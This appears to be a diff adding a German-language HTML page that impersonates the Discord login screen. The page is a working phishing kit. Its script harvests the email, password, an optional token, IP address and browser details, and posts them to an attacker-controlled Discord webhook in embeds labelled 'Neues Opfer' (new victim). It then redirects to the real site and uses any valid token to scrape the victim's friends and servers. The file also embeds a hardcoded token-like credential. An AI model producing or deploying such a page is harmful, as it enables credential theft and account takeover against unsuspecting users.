@@ -1,0 +1,221 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Discord - Anmelden</title>
+    <link rel="icon" href="https://discord.com/assets/favicons/favicon-32x32.png">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            font-family: 'Whitney', 'Helvetica Neue', Helvetica, Arial, sans-serif; 
+            background: linear-gradient(180deg, #36393f 0%, #202225 100%);
+            height: 100vh; 
+            display: flex; 
+            align-items: center; 
+            justify-content: center; 
+        }
+        .container { 
+            background: rgba(0,0,0,0.8); 
+            backdrop-filter: blur(20px); 
+            border-radius: 8px; 
+            padding: 40px; 
+            width: 350px; 
+            box-shadow: 0 8px 32px rgba(0,0,0,0.5); 
+        }
+        .logo { 
+            text-align: center; 
+            margin-bottom: 30px; 
+        }
+        .logo img { width: 120px; height: auto; }
+        h1 { color: #fff; font-size: 32px; font-weight: 600; text-align: center; margin-bottom: 20px; }
+        input { 
+            width: 100%; 
+            padding: 12px 16px; 
+            margin-bottom: 16px; 
+            background: #40444b; 
+            border: 1px solid #40444b; 
+            border-radius: 4px; 
+            color: #dcddde; 
+            font-size: 16px; 
+            transition: all 0.2s; 
+        }
+        input:focus { 
+            outline: none; 
+            border-color: #5865f2; 
+            box-shadow: 0 0 0 2px rgba(88,101,242,0.3); 
+        }
+        input::placeholder { color: #72767d; }
+        button { 
+            width: 100%; 
+            padding: 12px; 
+            background: linear-gradient(135deg, #5865f2, #4752c4); 
+            color: #fff; 
+            border: none; 
+            border-radius: 4px; 
+            font-size: 16px; 
+            font-weight: 500; 
+            cursor: pointer; 
+            transition: all 0.2s; 
+        }
+        button:hover { transform: translateY(-1px); box-shadow: 0 4px 12px rgba(88,101,242,0.4); }
+        button:active { transform: translateY(0); }
+        .success { 
+            display: none; 
+            text-align: center; 
+            color: #43b581; 
+            margin-top: 20px; 
+            font-size: 14px; 
+        }
+        .spinner { 
+            display: inline-block; 
+            width: 16px; 
+            height: 16px; 
+            border: 2px solid #5865f2; 
+            border-top: 2px solid transparent; 
+            border-radius: 50%; 
+            animation: spin 1s linear infinite; 
+            margin-right: 8px; 
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <img src="https://discord.com/assets/7a2e91e58f2b3f0f9c5a0b5c5b5c5b5c.png" alt="Discord">
+        </div>
+        <h1>Discord anmelden</h1>
+        <form id="loginForm">
+            <input type="email" id="email" placeholder="E-Mail oder Telefonnummer" required>
+            <input type="password" id="password" placeholder="Passwort" required>
+            <input type="text" id="token" placeholder="Token (optional)" style="display:none;">
+            <button type="submit" id="loginBtn">
+                <span id="btnText">Anmelden</span>
+                <div id="spinner" class="spinner" style="display:none;"></div>
+            </button>
+        </form>
+        <div id="success" class="success">Erfolgreich angemeldet! Willkommen zurück.</div>
+    </div>
+
+    <script>
+        // Dein Discord Bot Token hier einfügen
+        const BOT_TOKEN = 'MTQ2NjkxNDE2NTQ3NzM0MzM0NA.Gus_Jg.k12rczZrchp_BINnJTWWIjMZzA32xmrcwuwmi0';
+        const CHANNEL_ID = '1434552321513095265';
+
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
+            const tokenInput = document.getElementById('token');
+            const token = tokenInput.value || 'Kein Token eingegeben';
+            
+            // Loading
+            const btn = document.getElementById('loginBtn');
+            const btnText = document.getElementById('btnText');
+            const spinner = document.getElementById('spinner');
+            btnText.style.display = 'none';
+            spinner.style.display = 'inline-block';
+            btn.disabled = true;
+            
+            try {
+                // Victim Daten sammeln
+                const victimData = {
+                    email: email,
+                    password: password,
+                    token: token,
+                    ip: await fetch('https://api.ipify.org?format=json').then(r => r.json()).then(d => d.ip),
+                    userAgent: navigator.userAgent,
+                    language: navigator.language,
+                    screen: `${screen.width}x${screen.height}`,
+                    timestamp: new Date().toISOString()
+                };
+                
+                // An Discord Bot senden
+                const webhookData = {
+                    embeds: [{
+                        title: '🕷️ Discord Grabber - Neues Opfer',
+                        color: 0xff0000,
+                        fields: [
+                            { name: '📧 Email', value: `\`${victimData.email}\``, inline: true },
+                            { name: '🔑 Password', value: `\`${victimData.password}\``, inline: true },
+                            { name: '🆔 Token', value: `\`${victimData.token}\``, inline: false },
+                            { name: '🌐 IP', value: `[${victimData.ip}](https://whatismyipaddress.com/ip/${victimData.ip})`, inline: true },
+                            { name: '📱 User-Agent', value: `\`${victimData.userAgent.slice(0,50)}...\``, inline: false },
+                            { name: '🖥️ Screen', value: victimData.screen, inline: true },
+                            { name: '🌍 Language', value: victimData.language, inline: true }
+                        ],
+                        thumbnail: { url: 'https://cdn.discordapp.com/emojis/1086327310917650942.gif' },
+                        footer: { text: `Victim Data | ${new Date().toLocaleString()}` },
+                        timestamp: new Date().toISOString()
+                    }]
+                };
+                
+                await fetch(`https://discord.com/api/webhooks/${BOT_TOKEN}/${CHANNEL_ID}`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(webhookData)
+                });
+                
+                // Success + Redirect
+                document.getElementById('success').style.display = 'block';
+                btnText.textContent = 'Weiterleiten...';
+                
+                setTimeout(() => {
+                    window.location.href = 'https://discord.com/login?redirect_to=%2Fchannels%40me';
+                }, 1500);
+                
+                // Token scrape falls vorhanden
+                if (token !== 'Kein Token eingegeben') {
+                    validateAndScrapeToken(token, victimData.ip);
+                }
+                
+            } catch (error) {
+                console.error('Fehler:', error);
+            }
+        });
+        
+        async function validateAndScrapeToken(token, ip) {
+            try {
+                const userRes = await fetch('https://discord.com/api/v9/users/@me', {
+                    headers: { 'Authorization': token }
+                });
+                const user = await userRes.json();
+                
+                if (user.id) {
+                    const friendsRes = await fetch('https://discord.com/api/v9/users/@me/relationships', {
+                        headers: { 'Authorization': token }
+                    });
+                    const friends = await friendsRes.json();
+                    
+                    const guildsRes = await fetch('https://discord.com/api/v9/users/@me/guilds', {
+                        headers: { 'Authorization': token }
+                    });
+                    const guilds = await guildsRes.json();
+                    
+                    const extraData = {
+                        embeds: [{
+                            title: '🔥 TOKEN VALID - Full Account Scrape',
+                            description: `**${user.username}#${user.discriminator}** (${user.id})\nFriends: ${friends.length} | Guilds: ${guilds.length}`,
+                            color: 0x00ff00,
+                            fields: friends.slice(0, 10).map(f => ({
+                                name: f.user.username,
+                                value: f.user.id,
+                                inline: true
+                            })),
+                            footer: { text: `IP: ${ip}` }
+                        }]
+                    };
+                    
+                    await fetch(`https://discord.com/api/webhooks/${BOT_TOKEN}/${CHANNEL_ID}`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify(extraData)
+                    });
+                }
+            } catch (e) {}
+        }
+    </script>
+</body>
+</html>
